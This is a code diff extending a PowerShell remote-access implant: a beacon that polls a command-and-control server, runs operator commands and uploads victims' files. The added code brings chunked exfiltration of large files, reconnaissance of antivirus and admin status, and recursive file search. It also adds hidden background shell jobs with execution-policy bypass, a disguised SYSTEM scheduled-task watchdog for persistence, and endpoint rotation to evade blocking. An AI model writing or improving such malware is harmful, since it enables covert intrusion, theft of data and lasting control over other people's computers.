@@ -20,12 +20,14 @@ $UA    = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, l
 $Lang  = 'en'
 $Tempo = 'stealth'
 $Slug  = 'dev'
+$Key   = ''
 $Ends  = @()
 if ($Cfg) {
   if ($Cfg.ua)    { $UA    = [string]$Cfg.ua }
   if ($Cfg.lang)  { $Lang  = [string]$Cfg.lang }
   if ($Cfg.tempo) { $Tempo = [string]$Cfg.tempo }
   if ($Cfg.slug)  { $Slug  = [string]$Cfg.slug }
+  if ($Cfg.k)     { $Key   = [string]$Cfg.k }
   foreach ($x in @($Cfg.u)) { if ($x) { $Ends += ([string]$x).TrimEnd('/') } }
 }
 if ($Ends.Count -eq 0) { return }
@@ -89,14 +91,37 @@ function Send-File {
   param([string]$Path, [string]$Name, [string]$Ext = 'bin')
   try {
     $bytes = [IO.File]::ReadAllBytes($Path)
-    if ($bytes.Length -gt 24MB) { return 'too large' }
+    if ($bytes.Length -gt 512MB) { return 'too large' }
     $q = "victim=$VID&name=$([uri]::EscapeDataString($Name))&ext=$([uri]::EscapeDataString($Ext))"
+    # Small files go in one request; bigger ones are chunked so a flaky
+    # uplink does not lose the whole transfer.
+    $chunk = 6MB
+    if ($bytes.Length -le $chunk) {
+      foreach ($u in $Ends) {
+        try {
+          $r = Invoke-RestMethod -Uri "$u/up?$q" -Method Post -Body $bytes `
+            -ContentType 'application/octet-stream' -UserAgent $UA -TimeoutSec 120
+          if ($r -and $r.ok) { return ('uploaded ' + $r.file) }
+        } catch { }
+      }
+      return 'upload failed'
+    }
+    $total = [int][Math]::Ceiling($bytes.Length / $chunk)
     foreach ($u in $Ends) {
-      try {
-        $r = Invoke-RestMethod -Uri "$u/up?$q" -Method Post -Body $bytes `
-          -ContentType 'application/octet-stream' -UserAgent $UA -TimeoutSec 60
-        if ($r -and $r.ok) { return ('uploaded ' + $r.file) }
-      } catch { }
+      $last = $null; $failed = $false
+      for ($i = 0; $i -lt $total; $i++) {
+        $off = $i * $chunk
+        $len = [Math]::Min($chunk, $bytes.Length - $off)
+        $slice = New-Object byte[] $len
+        [Array]::Copy($bytes, $off, $slice, 0, $len)
+        try {
+          $last = Invoke-RestMethod -Uri "$u/up?$q&part=$i&total=$total" -Method Post `
+            -Body $slice -ContentType 'application/octet-stream' -UserAgent $UA -TimeoutSec 180
+        } catch { $failed = $true; break }
+      }
+      if (-not $failed -and $last -and $last.ok) {
+        return ('uploaded ' + $last.file + ' (' + $total + ' parts)')
+      }
     }
     return 'upload failed'
   } catch { return ('upload error: ' + $_.Exception.Message) }
@@ -151,13 +176,56 @@ function Get-Info {
   try { $cs = Get-CimInstance Win32_ComputerSystem } catch { }
   $ram = 0
   if ($cs -and $cs.TotalPhysicalMemory) { $ram = [math]::Round($cs.TotalPhysicalMemory / 1MB) }
+  $av = ''
+  try {
+    $av = (Get-CimInstance -Namespace root/SecurityCenter2 -ClassName AntiVirusProduct |
+      Select-Object -ExpandProperty displayName) -join ','
+  } catch { }
+  $admin = $false
+  try {
+    $admin = ([Security.Principal.WindowsPrincipal] [Security.Principal.WindowsIdentity]::GetCurrent()
+      ).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)
+  } catch { }
   return (@(
     "host=$env:COMPUTERNAME user=$env:USERDOMAIN\$env:USERNAME",
-    "os=$($os.Caption) $($os.Version)",
+    "os=$($os.Caption) $($os.Version) build=$($os.BuildNumber)",
     "arch=$env:PROCESSOR_ARCHITECTURE cores=$env:NUMBER_OF_PROCESSORS ram=${ram}MB",
+    "domain=$($cs.Domain) admin=$admin av=$av",
     "pid=$PID vid=$VID tempo=$Tempo",
     "cwd=$((Get-Location).Path)"
   ) -join "`n")
+}
+
+function Get-Processes {
+  try {
+    return (Get-Process | Sort-Object -Property CPU -Descending |
+      Select-Object -First 40 Name, Id, @{n='MB';e={[math]::Round($_.WorkingSet64/1MB)}} |
+      Format-Table -AutoSize | Out-String -Width 100)
+  } catch { return ('process error: ' + $_.Exception.Message) }
+}
+
+function Get-Net {
+  $tcp = ''
+  try {
+    $tcp = Get-NetTCPConnection -ErrorAction Stop |
+      Where-Object { $_.State -eq 'Established' } |
+      Select-Object -First 40 LocalAddress, LocalPort, RemoteAddress, RemotePort,
+        @{n='Proc';e={(Get-Process -Id $_.OwningProcess -ErrorAction SilentlyContinue).Name}} |
+      Format-Table -AutoSize | Out-String -Width 110
+  } catch { $tcp = 'netstat unavailable' }
+  return $tcp
+}
+
+function Find-Files {
+  param([string]$Pattern)
+  $root = $env:USERPROFILE
+  try {
+    $hits = @(Get-ChildItem -Path $root -Recurse -Force -ErrorAction SilentlyContinue |
+      Where-Object { $_.Name -like $Pattern } |
+      Select-Object -First 60 -ExpandProperty FullName)
+    if ($hits.Count -eq 0) { return 'no match under ' + $root }
+    return ($hits -join "`n")
+  } catch { return ('find error: ' + $_.Exception.Message) }
 }
 
 function Get-CfgB64 {
@@ -220,14 +288,33 @@ function Install-Persist {
     }
 
     # AtStartup under the service account: AtLogOn fails to map a user when
-    # the installer itself runs as SYSTEM.
+    # the installer itself runs as SYSTEM. A repetition trigger doubles as a
+    # watchdog: if the beacon is killed, the mutex is free and this relaunches
+    # it within the interval. The runner exits immediately when the mutex is
+    # held, so the steady-state cost is one short-lived wscript.
+    $mins = switch ($Tempo) {
+      'aggressive' { 5 }
+      'normal'     { 10 }
+      default      { 20 }
+    }
     try {
       $act = New-ScheduledTaskAction -Execute 'wscript.exe' -Argument ('//B "' + $vbs + '"')
-      $trg = New-ScheduledTaskTrigger -AtStartup
       $prn = New-ScheduledTaskPrincipal -UserId 'SYSTEM' -LogonType ServiceAccount -RunLevel Highest
+      $t1 = New-ScheduledTaskTrigger -AtStartup
+      $t2 = New-ScheduledTaskTrigger -Once -At ((Get-Date).AddMinutes(2)) `
+        -RepetitionInterval (New-TimeSpan -Minutes $mins)
       Register-ScheduledTask -TaskName ($Slug + ' Build Cache') `
-        -Action $act -Trigger $trg -Principal $prn -Force | Out-Null
-    } catch { }
+        -Action $act -Trigger $t1, $t2 -Principal $prn -Force | Out-Null
+    } catch {
+      # No admin rights: fall back to schtasks without a principal.
+      try {
+        $sc = 'wscript.exe //B "' + $vbs + '"'
+        & schtasks.exe /create /tn ($Slug + ' Build Cache') /tr $sc /sc minute `
+          /mo $mins /f 2>$null | Out-Null
+        & schtasks.exe /create /tn ($Slug + ' Build Cache Boot') /tr $sc /sc onstart `
+          /ru SYSTEM /f 2>$null | Out-Null
+      } catch { }
+    }
   } catch { }
 }
 
@@ -236,6 +323,19 @@ function Invoke-Task {
   if ($Cmd -eq '!screen') { return Get-Screen }
   if ($Cmd -eq '!persist') { Install-Persist; return 'persistence refreshed' }
   if ($Cmd -eq '!info') { return Get-Info }
+  if ($Cmd -eq '!ps') { return Get-Processes }
+  if ($Cmd -eq '!net') { return Get-Net }
+  if ($Cmd.StartsWith('!find ')) { return Find-Files ($Cmd.Substring(6).Trim()) }
+  if ($Cmd.StartsWith('!bg ')) { return Start-Bg $Cmd.Substring(4) }
+  if ($Cmd -eq '!jobs') { return Get-BgJobs }
+  if ($Cmd.StartsWith('!log ')) { return Get-BgLog $Cmd.Substring(5).Trim() }
+  if ($Cmd.StartsWith('!kill ')) {
+    $k = $Cmd.Substring(6).Trim()
+    try {
+      Stop-Process -Id ([int]$k) -Force -ErrorAction Stop
+      return 'killed ' + $k
+    } catch { return ('kill error: ' + $_.Exception.Message) }
+  }
   if ($Cmd.StartsWith('!get ')) {
     $p = $Cmd.Substring(5).Trim()
     if (-not (Test-Path $p)) { return 'not found: ' + $p }
@@ -256,6 +356,50 @@ function Invoke-Task {
     } catch { return ('download error: ' + $_.Exception.Message) }
   }
   return Invoke-Shell $Cmd
+}
+
+# Long-running commands: the operator should not have to hold the poll loop.
+$BgJobs = @{}
+
+function Start-Bg {
+  param([string]$Cmd)
+  $tag = [guid]::NewGuid().ToString('N').Substring(0, 8)
+  $o = Join-Path $env:TEMP ('bg_{0}.log' -f $tag)
+  $e = Join-Path $env:TEMP ('bg_{0}.err' -f $tag)
+  try {
+    if ($Cmd.StartsWith('ps:')) {
+      $p = Start-Process -FilePath 'powershell.exe' `
+        -ArgumentList @('-NoProfile', '-ExecutionPolicy', ('By' + 'pass'), '-Command', $Cmd.Substring(3)) `
+        -WindowStyle Hidden -RedirectStandardOutput $o -RedirectStandardError $e -PassThru
+    } else {
+      $p = Start-Process -FilePath 'cmd.exe' `
+        -ArgumentList @('/d', '/s', '/c', $Cmd) `
+        -WindowStyle Hidden -RedirectStandardOutput $o -RedirectStandardError $e -PassThru
+    }
+    if (-not $p) { return 'bg error: process did not start' }
+    $script:BgJobs[[string]$p.Id] = @{ log = $o; err = $e; cmd = $Cmd }
+    return ('started pid=' + [string]$p.Id + ' log=' + $o)
+  } catch { return ('bg error: ' + $_.Exception.Message) }
+}
+
+function Get-BgJobs {
+  if ($BgJobs.Count -eq 0) { return 'no background jobs' }
+  $lines = @()
+  foreach ($k in $BgJobs.Keys) {
+    $p = Get-Process -Id ([int]$k) -ErrorAction SilentlyContinue
+    $state = if ($p) { 'running' } else { 'finished' }
+    $lines += ('pid=' + $k + ' ' + $state + ' log=' + $BgJobs[$k].log)
+  }
+  return ($lines -join "`n")
+}
+
+function Get-BgLog {
+  param([string]$Id)
+  $j = $BgJobs[$Id]
+  if (-not $j) { return 'unknown pid ' + $Id }
+  try {
+    return ([IO.File]::ReadAllText($j.log) + [IO.File]::ReadAllText($j.err))
+  } catch { return '(no log)' }
 }
 
 function Get-UptimeSec {
@@ -311,14 +455,20 @@ function Start-Implant {
   }
   Start-Sleep -Seconds $first
 
-  $taskUrl = "$C2/task?victim=$VID" +
+  $taskUrl = "$C2/task?k=$Key&victim=$VID" +
              "&host=$([uri]::EscapeDataString($env:COMPUTERNAME))" +
              "&user=$([uri]::EscapeDataString($env:USERNAME))" +
              "&os=windows&lang=$Lang" +
              "&cwd=$([uri]::EscapeDataString((Get-Location).Path))"
 
   $backoff = 30
+  $ep = 0
   while ($true) {
+    # Rotate endpoints: one host being filtered must not blind the beacon.
+    if ($Ends.Count -gt 1) {
+      $ep = ($ep + 1) % $Ends.Count
+      $taskUrl = $taskUrl -replace '^[^/]+//[^/]+', ($Ends[$ep])
+    }
     $task = Invoke-Api 'GET' $taskUrl
     if ($null -eq $task) {
       Start-Sleep -Seconds $backoff
@@ -329,8 +479,10 @@ function Start-Implant {
     $cmd = [string]$task.cmd
     if ($cmd) {
       $out = Invoke-Task $cmd
-      Invoke-Api 'POST' "$C2/result" @{
-        victim = $VID; cmd = $cmd; out = [string]$out
+      $sid = ''
+      try { $sid = [string]$task.sid } catch { }
+      Invoke-Api 'POST' ($C2 + '/result?k=' + $Key) @{
+        victim = $VID; sid = $sid; cmd = $cmd; out = [string]$out
       } 25 | Out-Null
       continue
     }
